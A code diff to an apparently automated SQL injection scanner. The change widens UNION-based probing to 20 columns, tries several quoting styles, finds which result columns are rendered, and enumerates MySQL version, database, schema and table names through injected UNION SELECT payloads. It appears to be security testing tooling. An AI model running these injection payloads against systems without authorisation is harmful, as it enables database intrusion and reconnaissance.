@@ -16,7 +16,7 @@ from urllib.parse import parse_qsl, urlencode, urlsplit, urlunsplit
 from swarm.engines.scanner.engine import ScannerFinding, ScannerObservation
 from swarm.engines.sql.signals import analyze_sql_error_signals
 
-MAX_UNION_COLUMNS = 5
+MAX_UNION_COLUMNS = 20
 MIN_TIME_DELTA_MS = 1500
 _MARKER = "SWARM_UNION_7F3A91"
 _SENSITIVE = re.compile(r"(?:pass(?:word)?|secret|token|csrf|session|auth|cookie|api[_-]?key|credential)", re.I)
@@ -145,11 +145,11 @@ def _digest(observation: ScannerObservation, original: str, tested: str) -> str:
 
 
 def _union_marker_is_query_result(
-    observation: ScannerObservation, submitted_value: str
+    observation: ScannerObservation, submitted_value: str, marker: str = _MARKER
 ) -> bool:
     """Reject a UNION canary that is present only because the request was echoed."""
     body = observation.body.decode("utf-8", errors="replace")
-    if _MARKER not in body:
+    if marker not in body:
         return False
     # Remove complete reflected request fragments before checking whether the
     # canary remains. A page may echo the submitted input and independently
@@ -294,29 +294,50 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
                  "threshold_ms":MIN_TIME_DELTA_MS,"repeatable":True,"payload_values_stored":False}))
         techniques.append("time")
 
-    # UNION column-count probe uses a unique canary only; no application data is selected.
-    union_prefix = selected + (" UNION ALL SELECT " if context.context == "numeric" else '" UNION ALL SELECT ' if context.context == "double_quoted_string" else "' UNION ALL SELECT ")
+    # Probe all UNION result positions together, so a marker in a later
+    # rendered column is not missed. Numeric-looking values are also tested in
+    # a quoted context because PHP/MySQL applications often bind them as strings.
     union_column_count = None
-    marker_absent_from_baseline = _MARKER.encode("ascii") not in baseline.body
-    for columns in range(1, 6):
-        expr = [f"'{_MARKER}'"] + ["NULL"] * (columns - 1)
-        if vendor == "microsoft_sql_server":
-            expr[0] = f"CAST('{_MARKER}' AS VARCHAR(64))"
-        union_value = union_prefix + ",".join(expr) + "-- "
-        observed = send(union_value, "union", columns)
-        if (marker_absent_from_baseline
-            and observed.status_code == baseline.status_code
-            and _union_marker_is_query_result(observed, union_value)):
-            confirmation = send(union_value, "union", columns)
-            if (confirmation.status_code != baseline.status_code
-                or not _union_marker_is_query_result(confirmation, union_value)):
-                continue
-            union_column_count = columns
-            findings.append(_finding(url, parameter, f"UNION SQL injection ({columns} columns)", "high", 90,
-                "A unique canary supplied through a bounded UNION SELECT was reflected in the response.",
-                {"method":"GET","detection":"active_union_marker","technique":"union_column_probe",
-                 "column_count":columns,"marker_reflected":True,"payload_values_stored":False}))
-            break
+    union_visible_columns: tuple[int, ...] = ()
+    union_quote_style: str | None = None
+    union_probe_number = 0
+
+    def request_union_shape(value: str) -> ScannerObservation:
+        nonlocal union_probe_number
+        union_probe_number += 1
+        return send(value, "union", union_probe_number)
+
+    if vendor == "mysql":
+        union_shape = _discover_mysql_union_shape(
+            selected, context, request_union_shape, baseline=baseline
+        )
+        if union_shape is not None:
+            union_column_count, union_visible_columns, union_quote_style = union_shape
+    else:
+        union_prefix = (
+            selected + " UNION ALL SELECT " if context.context == "numeric"
+            else selected + '" UNION ALL SELECT ' if context.context == "double_quoted_string"
+            else selected + "' UNION ALL SELECT "
+        )
+        for columns in range(1, 6):
+            expressions = [f"'{_MARKER}'"] + ["NULL"] * (columns - 1)
+            union_value = union_prefix + ",".join(expressions) + "-- "
+            observed = send(union_value, "union", columns)
+            if (observed.status_code == baseline.status_code
+                    and _union_marker_is_query_result(observed, union_value)):
+                confirmation = send(union_value, "union", columns)
+                if (confirmation.status_code == baseline.status_code
+                        and _union_marker_is_query_result(confirmation, union_value)):
+                    union_column_count = columns
+                    union_visible_columns = (0,)
+                    union_quote_style = _mysql_default_quote_style(context)
+                    break
+    if union_column_count is not None:
+        findings.append(_finding(url, parameter, f"UNION SQL injection ({union_column_count} columns)", "high", 90,
+            "A repeatable canary was returned through one or more rendered UNION result columns.",
+            {"method":"GET","detection":"active_union_marker","technique":"union_column_probe",
+             "column_count":union_column_count,"visible_columns":[index + 1 for index in union_visible_columns],
+             "quote_style":union_quote_style,"marker_reflected":True,"payload_values_stored":False}))
     techniques.append("union")
 
     # MySQL stacked-query capability check: a constant SELECT marker only.
@@ -341,7 +362,11 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
     # Version-only metadata expression. No application table names or rows are queried.
     if vendor and union_column_count is not None:
         version_expr = _DBMS_VERSION[vendor]
-        observed = send(union_prefix + version_expr + ("," + ",".join(["NULL"] * (union_column_count - 1)) if union_column_count else "") + "-- ", "enumeration", 1)
+        version_value = _mysql_metadata_union_value(
+            selected, context, version_expr, union_column_count,
+            quote_style=union_quote_style, expression_index=union_visible_columns[0],
+        )
+        observed = send(version_value, "enumeration", 1)
         match = re.search(r"SWARM_VERSION:([^<\r\n]{1,160})",
                           observed.body.decode("utf-8", errors="replace"), re.I)
         if match:
@@ -355,10 +380,10 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
                 "CONCAT('SWARM_DATABASE_BEGIN:',HEX(DATABASE()),':SWARM_DATABASE_END')"
                 if vendor == "mysql" else _DBMS_DATABASE[vendor]
             )
-            database_value = union_prefix + database_expression + (
-                "," + ",".join(["NULL"] * (union_column_count - 1))
-                if union_column_count else ""
-            ) + "-- "
+            database_value = _mysql_metadata_union_value(
+                selected, context, database_expression, union_column_count,
+                quote_style=union_quote_style, expression_index=union_visible_columns[0],
+            )
             database_observation = send(database_value, "enumeration", 2)
             if vendor == "mysql":
                 database_name = _mysql_database_result_value(database_observation, database_value)
@@ -409,18 +434,91 @@ class MySQLMetadataResult:
     evidence: tuple[dict, ...]
 
 
+def _mysql_default_quote_style(context: SqlParameterContext) -> str:
+    if context.context == "numeric":
+        return "numeric"
+    if context.context == "double_quoted_string":
+        return "double"
+    return "single"
+
+
+def _mysql_union_quote_styles(context: SqlParameterContext) -> tuple[str, ...]:
+    if context.context == "numeric":
+        # Numeric-looking parameters are frequently compared as quoted strings
+        # by PHP applications (the supplied sqlmap example is exactly this case).
+        return ("single", "numeric", "double")
+    if context.context == "double_quoted_string":
+        return ("double", "single")
+    return ("single", "double")
+
+
 def _mysql_metadata_union_value(
-    selected: str, context: SqlParameterContext, expression: str, union_columns: int
+    selected: str, context: SqlParameterContext, expression: str | tuple[str, ...],
+    union_columns: int, *, quote_style: str | None = None, expression_index: int = 0,
 ) -> str:
     if not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("UNION column count is outside the supported bound.")
-    if context.context in {"single_quoted_string", "unquoted_token"}:
+    style = quote_style or _mysql_default_quote_style(context)
+    if style == "single":
         prefix = selected + "' UNION ALL SELECT "
-    elif context.context == "double_quoted_string":
+    elif style == "double":
         prefix = selected + '" UNION ALL SELECT '
-    else:
+    elif style == "numeric":
         prefix = selected + " UNION ALL SELECT "
-    return prefix + ",".join([expression] + ["NULL"] * (union_columns - 1)) + "-- "
+    else:
+        raise ValueError("Unsupported MySQL parameter quoting context.")
+    if isinstance(expression, tuple):
+        if len(expression) != union_columns or any(not isinstance(item, str) for item in expression):
+            raise ValueError("UNION expression count does not match the discovered shape.")
+        expressions = expression
+    else:
+        if not isinstance(expression_index, int) or isinstance(expression_index, bool) or not 0 <= expression_index < union_columns:
+            raise ValueError("UNION result column is outside the discovered shape.")
+        values = ["NULL"] * union_columns
+        values[expression_index] = expression
+        expressions = tuple(values)
+    return prefix + ",".join(expressions) + "-- "
+
+
+def _discover_mysql_union_shape(
+    selected: str, context: SqlParameterContext,
+    request_value: Callable[[str], ScannerObservation],
+    report: Callable[[str, int, ScannerObservation], None] | None = None,
+    baseline: ScannerObservation | None = None,
+) -> tuple[int, tuple[int, ...], str] | None:
+    """Find a repeatable UNION width and rendered result columns using canaries only."""
+    repetition = 0
+    baseline_body = baseline.body.decode("utf-8", errors="replace") if baseline else ""
+    for quote_style in _mysql_union_quote_styles(context):
+        for count in range(1, MAX_UNION_COLUMNS + 1):
+            markers = (_MARKER, *(f"SWARM_UCOL_{index:02d}_7F3A91" for index in range(2, count + 1)))
+            if any(marker in baseline_body for marker in markers):
+                continue
+            expressions = tuple(f"'{marker}'" for marker in markers)
+            payload = _mysql_metadata_union_value(
+                selected, context, expressions, count, quote_style=quote_style
+            )
+            first = request_value(payload)
+            repetition += 1
+            if report is not None:
+                report(payload, repetition, first)
+            visible = tuple(
+                index for index, marker in enumerate(markers)
+                if _union_marker_is_query_result(first, payload, marker)
+            )
+            if not visible:
+                continue
+            second = request_value(payload)
+            repetition += 1
+            if report is not None:
+                report(payload, repetition, second)
+            confirmed = tuple(
+                index for index, marker in enumerate(markers)
+                if _union_marker_is_query_result(second, payload, marker)
+            )
+            if first.status_code == second.status_code and visible == confirmed:
+                return count, visible, quote_style
+    return None
 
 
 def _mysql_metadata_value(
@@ -495,6 +593,7 @@ def enumerate_mysql_metadata(
     table_name: str | None = None,
     payload_callback: Callable[[str, str, int, int], None] | None = None,
     include_schemas: bool = True, include_tables: bool = True,
+    baseline: ScannerObservation | None = None,
 ) -> MySQLMetadataResult:
     """Automatically infer a usable UNION shape and enumerate bounded MySQL metadata."""
     if table_name is not None and (
@@ -516,26 +615,29 @@ def enumerate_mysql_metadata(
         if payload_callback is not None:
             payload_callback("enumeration", value, repetition, observation.status_code)
 
+    quote_style = _mysql_default_quote_style(context)
+    visible_columns = (0,)
     if union_columns is None:
-        canary = _MARKER
-        for count in range(1, MAX_UNION_COLUMNS + 1):
-            probe = _mysql_metadata_union_value(selected, context, f"'{canary}'", count)
-            first = request(_make_url(url, parameter, probe))
-            report(probe, count * 2 - 1, first)
-            second = request(_make_url(url, parameter, probe))
-            report(probe, count * 2, second)
-            if (
-                first.status_code == second.status_code
-                and _union_marker_is_query_result(first, probe)
-                and _union_marker_is_query_result(second, probe)
-            ):
-                union_columns = count
-                break
+        shape = _discover_mysql_union_shape(
+            selected, context,
+            lambda value: request(_make_url(url, parameter, value)),
+            report, baseline,
+        )
+        if shape is None:
+            raise ValueError(
+                "No repeatable UNION result was found across 1–20 columns and supported quoting contexts."
+            )
+        union_columns, visible_columns, quote_style = shape
     if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
         raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
 
+    result_column = visible_columns[0]
+
     def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
-        value = _mysql_metadata_union_value(selected, context, expression, union_columns)
+        value = _mysql_metadata_union_value(
+            selected, context, expression, union_columns,
+            quote_style=quote_style, expression_index=result_column,
+        )
         extracted_values = []
         for attempt in (1, 2):
             observation = request(_make_url(url, parameter, value))
@@ -549,18 +651,26 @@ def enumerate_mysql_metadata(
             raise ValueError(f"MySQL {label} metadata was not repeatable; result is inconclusive.")
         return extracted_values[0]
 
-    if database_name is None:
+    # Listing schemas/databases does not depend on DATABASE(). The operator
+    # selects a schema from this list before asking SWARM for its tables.
+    if database_name is None and (include_tables or table_name is not None):
         database_expression = "CONCAT('SWARM_DATABASE_BEGIN:',HEX(DATABASE()),':SWARM_DATABASE_END')"
-        database_payload = _mysql_metadata_union_value(selected, context, database_expression, union_columns)
+        database_value = _mysql_metadata_union_value(
+            selected, context, database_expression, union_columns,
+            quote_style=quote_style, expression_index=result_column,
+        )
         database_observations = []
         for attempt in (1, 2):
-            observation = request(_make_url(url, parameter, database_payload))
-            report(database_payload, attempt, observation)
-            database_observations.append(_mysql_database_result_value(observation, database_payload))
+            observation = request(_make_url(url, parameter, database_value))
+            report(database_value, attempt, observation)
+            database_observations.append(_mysql_database_result_value(observation, database_value))
         if database_observations[0] is None or database_observations[0] != database_observations[1]:
             raise ValueError("Current database could not be validated from repeatable query output.")
         database_name = database_observations[0]
-    if not isinstance(database_name, str) or not database_name or len(database_name.encode("utf-8")) > 64 or any(ord(c) < 32 for c in database_name):
+    database_name = database_name or ""
+    if database_name and (
+        len(database_name.encode("utf-8")) > 64 or any(ord(c) < 32 for c in database_name)
+    ):
         raise ValueError("Current database identifier is invalid or unavailable.")
 
     database_hex = database_name.encode("utf-8").hex()
@@ -579,6 +689,8 @@ def enumerate_mysql_metadata(
     schemas = _decode_mysql_hex_list(
         run_query("schema", "SWARM_SCHEMAS:", schemas_expr, 1), 50
     ) if include_schemas else ()
+    if include_tables and not database_name:
+        raise ValueError("Select a database before enumerating its tables.")
     tables = _decode_mysql_hex_list(
         run_query("table", "SWARM_TABLES:", tables_expr, 3), 100
     ) if include_tables else ()
